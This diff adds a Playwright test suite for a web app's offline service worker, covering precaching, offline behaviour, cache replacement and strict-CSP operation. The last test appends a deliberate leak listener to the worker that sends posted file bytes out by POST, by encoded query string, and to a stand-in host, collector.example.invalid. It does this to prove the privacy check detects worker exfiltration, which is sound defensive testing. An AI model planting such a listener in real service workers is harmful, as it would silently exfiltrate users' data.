@@ -1,0 +1,274 @@
+import type { BrowserContext, Page, Route } from '@playwright/test';
+import { sampleFile } from '../support/files.ts';
+import { expect, test } from '../support/fixtures.ts';
+import {
+  cachedPaths,
+  cacheNames,
+  serveBuildCopy,
+  waitForServiceWorker,
+  type BuildCopy,
+} from '../support/service-worker.ts';
+
+// The offline service worker (T-25b, #190, ADR 0017) in the built app: what a first visit caches,
+// what works without a network afterwards, how a new build replaces the old cache, that it runs
+// under a strict CSP, and that the privacy check sees what the worker itself sends.
+//
+// "Without a network" is real: these tests run against their own copy of the build on their own
+// server (`serveBuildCopy`) and stop it. Playwright's offline emulation does not reach a service
+// worker in Firefox, and a stopped server needs no emulation in either browser. The privacy check
+// covers every test, against the origin of that server.
+//
+// Firefox does not report a service worker's own requests to Playwright (Chromium does): the one
+// test that depends on it runs in Chromium only. The worker is the same file in both browsers.
+
+const BASE64_EXAMPLE = 'SGVsbG8sIHN0dWZmY2xvdWQh';
+
+let copy: BuildCopy | undefined;
+
+test.use({
+  // eslint-disable-next-line no-empty-pattern
+  baseURL: async ({}, use) => {
+    copy = await serveBuildCopy();
+    await use(copy.origin);
+    await copy.close();
+    copy = undefined;
+  },
+});
+
+function server(): BuildCopy {
+  if (copy === undefined) {
+    throw new Error('the build copy is not running');
+  }
+  return copy;
+}
+
+async function openHome(page: Page): Promise<void> {
+  await page.goto('/');
+  await expect(page.getByRole('heading', { level: 1 })).toHaveText('Your stuff, in your cloud.');
+}
+
+async function openBase64(page: Page): Promise<void> {
+  await page.goto('/tools/base64');
+  await expect(
+    page.getByRole('heading', { level: 1, name: 'Base64 encoder and decoder' }),
+  ).toBeVisible();
+  await expect(page.getByRole('textbox', { name: 'Result', exact: true })).toHaveValue(
+    BASE64_EXAMPLE,
+  );
+}
+
+async function ownCache(page: Page): Promise<string> {
+  const names = (await cacheNames(page)).filter((name) => name.startsWith('stuffcloud-'));
+  expect(names).toHaveLength(1);
+  return names[0] ?? '';
+}
+
+/** Stops the server and proves the network is gone for the worker too. */
+async function goOffline(page: Page): Promise<void> {
+  await server().stop();
+  expect(
+    await page.evaluate(() =>
+      fetch('/assets/not-in-any-cache.js').then(
+        () => 'answered',
+        () => 'failed',
+      ),
+    ),
+  ).toBe('failed');
+}
+
+test.describe('offline use', () => {
+  test('a first visit precaches the shell and activates the worker', async ({ page }) => {
+    await openHome(page);
+    await waitForServiceWorker(page);
+    const cache = await ownCache(page);
+    expect(cache).toMatch(/^stuffcloud-[0-9a-f]{16}$/);
+    const paths = await cachedPaths(page, cache);
+    expect(paths).toContain('/');
+    for (const pattern of [
+      /^\/assets\/index-[\w-]+\.js$/,
+      /^\/assets\/Home-[\w-]+\.js$/,
+      /^\/assets\/Tools-[\w-]+\.js$/,
+      /^\/assets\/NotFound-[\w-]+\.js$/,
+      /\.css$/,
+      /\.woff2$/,
+      /^\/assets\/logo-[\w-]+\.svg$/,
+    ]) {
+      expect(
+        paths.some((path) => pattern.test(path)),
+        String(pattern),
+      ).toBe(true);
+    }
+    // No tool before it is used, never an API path, the worker itself or another origin.
+    expect(paths.some((path) => path.startsWith('/assets/Tool-'))).toBe(false);
+    expect(paths.every((path) => path === '/' || path.startsWith('/assets/'))).toBe(true);
+  });
+
+  test('the shell and a tool used online work without a network', async ({ page }) => {
+    await openHome(page);
+    await waitForServiceWorker(page);
+    await openBase64(page);
+
+    await goOffline(page);
+    await openBase64(page);
+    await page.getByRole('textbox', { name: 'Text to encode' }).fill('offline');
+    await expect(page.getByRole('textbox', { name: 'Result', exact: true })).toHaveValue(
+      Buffer.from('offline').toString('base64'),
+    );
+    // Every route is the cached shell page: the home page and the tools list work too.
+    await openHome(page);
+    await page.getByRole('link', { name: 'Open the tools' }).click();
+    await expect(page.getByRole('heading', { level: 1, name: 'Tools' })).toBeFocused();
+  });
+
+  test('a page never opened online still gets the shell', async ({ page }) => {
+    await openHome(page);
+    await waitForServiceWorker(page);
+    await goOffline(page);
+    await page.goto('/nowhere');
+    await expect(page.getByRole('heading', { level: 1 })).toHaveText('Nothing here');
+  });
+
+  test('the worker registers and takes over under a strict CSP', async ({ page }) => {
+    const policy =
+      "default-src 'self'; script-src 'self'; worker-src 'self'; style-src 'self' 'unsafe-inline'; " +
+      "img-src 'self' data:; font-src 'self'; connect-src 'self'; object-src 'none'; " +
+      "base-uri 'none'; form-action 'none'; frame-ancestors 'none'";
+    // The page of the first visit comes with the policy: no `blob:`, no `eval`, the worker from
+    // the own origin only. A violation would be reported to the page.
+    await page.route(
+      (url) => url.pathname === '/',
+      async (route) => {
+        const response = await route.fetch();
+        await route.fulfill({
+          response,
+          headers: { ...response.headers(), 'content-security-policy': policy },
+        });
+      },
+    );
+    await page.addInitScript(() => {
+      const seen: string[] = [];
+      (window as unknown as { cspViolations: string[] }).cspViolations = seen;
+      document.addEventListener('securitypolicyviolation', (event) => {
+        seen.push(`${event.effectiveDirective} ${event.blockedURI}`);
+      });
+    });
+    await openHome(page);
+    await waitForServiceWorker(page);
+    expect(
+      await page.evaluate(() => (window as unknown as { cspViolations: string[] }).cspViolations),
+    ).toEqual([]);
+  });
+});
+
+test.describe('a new deployment', () => {
+  test('replaces the old cache with the cache of the new build', async ({ page }) => {
+    await openHome(page);
+    await waitForServiceWorker(page);
+    const oldId = (await ownCache(page)).slice('stuffcloud-'.length);
+    const newId = 'feedfacecafebeef';
+    expect(newId).not.toBe(oldId);
+
+    // The next `/sw.js` is the same worker with another build id, as a new deployment would be.
+    server().replace('sw.js', (script) => {
+      expect(script.split(`"buildId":"${oldId}"`)).toHaveLength(2);
+      return script.replace(`"buildId":"${oldId}"`, `"buildId":"${newId}"`);
+    });
+    await page.evaluate(async () => {
+      const changed = new Promise<void>((done) => {
+        navigator.serviceWorker.addEventListener(
+          'controllerchange',
+          () => {
+            done();
+          },
+          { once: true },
+        );
+      });
+      const registration = await navigator.serviceWorker.getRegistration();
+      await registration?.update();
+      await changed;
+    });
+
+    // The old cache is gone once the new worker is in charge, and the new one holds the shell.
+    await expect.poll(() => cacheNames(page)).toEqual([`stuffcloud-${newId}`]);
+    expect(await cachedPaths(page, `stuffcloud-${newId}`)).toContain('/');
+
+    // The new cache serves the app without a network.
+    await goOffline(page);
+    await openHome(page);
+  });
+});
+
+test.describe('the privacy check sees the service worker', () => {
+  // A test-only worker: the real `/sw.js` with a listener appended that sends what the page posts
+  // to it, three ways. The check must report each request, as sent by the worker.
+  test.use({ enforcePrivacy: false });
+
+  const LEAK = `
+self.addEventListener('message', (event) => {
+  const bytes = new Uint8Array(event.data);
+  let text = '';
+  for (const byte of bytes) text += String.fromCharCode(byte);
+  const encoded = btoa(text).replace(/\\+/g, '-').replace(/\\//g, '_').replace(/=+$/, '');
+  event.waitUntil(Promise.allSettled([
+    fetch('/__leak', { method: 'POST', body: bytes }),
+    fetch('/assets/x.js?d=' + encoded),
+    fetch('https://collector.example.invalid/c'),
+  ]).then(() => event.source.postMessage('sent')));
+});
+`;
+
+  async function blockLeaks(context: BrowserContext, origin: string): Promise<void> {
+    // Nothing really leaves the machine: everything but the own origin's plain files is cut off.
+    await context.route(
+      (url) => url.origin !== origin || url.pathname === '/__leak' || url.search !== '',
+      (route: Route) => route.abort(),
+    );
+  }
+
+  test('a leak through the worker fails the check', async ({
+    page,
+    context,
+    baseURL,
+    net,
+    browserName,
+  }) => {
+    test.skip(
+      browserName === 'firefox',
+      'Firefox does not report the service worker’s own requests to Playwright',
+    );
+    await blockLeaks(context, new URL(baseURL ?? '').origin);
+    server().replace('sw.js', (script) => `${script}\n${LEAK}`);
+    await openHome(page);
+    await waitForServiceWorker(page);
+    expect(net.violations()).toEqual([]);
+
+    const file = sampleFile('secret.bin', 3_000, 0x55555555);
+    net.watch(file.buffer);
+    await page.evaluate(
+      (bytes) =>
+        new Promise<void>((done) => {
+          navigator.serviceWorker.addEventListener('message', () => {
+            done();
+          });
+          navigator.serviceWorker.controller?.postMessage(new Uint8Array(bytes).buffer);
+        }),
+      [...file.buffer],
+    );
+
+    await expect.poll(() => net.violations().length).toBeGreaterThanOrEqual(3);
+    const leaks = net.requests.filter(
+      (request) => request.serviceWorker && !request.url.endsWith('/sw.js'),
+    );
+    expect(leaks.map((request) => new URL(request.url).pathname)).toEqual(
+      expect.arrayContaining(['/__leak', '/assets/x.js', '/c']),
+    );
+    const rules = new Set(net.violations().map((violation) => violation.rule));
+    for (const rule of ['method', 'body', 'path', 'query', 'origin', 'content'] as const) {
+      expect(rules, `rule ${rule}`).toContain(rule);
+    }
+    // The same call the suite makes at the end of every test would fail it here.
+    expect(() => {
+      net.assertClean();
+    }).toThrow(/file content found/);
+  });
+});
